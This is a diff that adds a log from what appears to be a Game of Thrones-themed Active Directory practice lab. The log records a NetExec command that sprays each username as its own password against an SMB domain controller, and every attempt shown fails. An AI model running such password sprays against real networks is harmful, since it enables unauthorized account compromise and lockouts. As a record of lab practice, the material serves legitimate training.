@@ -1,0 +1,26 @@
+# 2026-06-27T05:57:21-10:00
+# phase: 4.2_initial-access
+# tag:   09_spray-userispass
+# command: nxc smb 192.168.56.10 -u /home/kali/Desktop/GOAD-DOC/4.2_initial-access/_wordlists/users_all.txt -p /home/kali/Desktop/GOAD-DOC/4.2_initial-access/_wordlists/users_all.txt -d sevenkingdoms.local --no-bruteforce --continue-on-success
+---
+SMB                      192.168.56.10   445    KINGSLANDING     [*] Windows 10 / Server 2019 Build 17763 x64 (name:KINGSLANDING) (domain:sevenkingdoms.local) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\joffrey.baratheon:joffrey.baratheon STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\robert.baratheon:robert.baratheon STATUS_ACCOUNT_RESTRICTION
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\jaime.lannister:jaime.lannister STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\cersei.lannister:cersei.lannister STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\tywin.lannister:tywin.lannister STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\stannis.baratheon:stannis.baratheon STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\eddard.stark:eddard.stark STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\catelyn.stark:catelyn.stark STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\robb.stark:robb.stark STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\sansa.stark:sansa.stark STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\arya.stark:arya.stark STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\brandon.stark:brandon.stark STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\jon.snow:jon.snow STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\samwell.tarly:samwell.tarly STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\hodor:hodor STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\sql_svc:sql_svc STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\daenerys.targaryen:daenerys.targaryen STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\viserys.targaryen:viserys.targaryen STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\jorah.mormont:jorah.mormont STATUS_LOGON_FAILURE
+SMB                      192.168.56.10   445    KINGSLANDING     [-] sevenkingdoms.local\khal.drogo:khal.drogo STATUS_LOGON_FAILURE
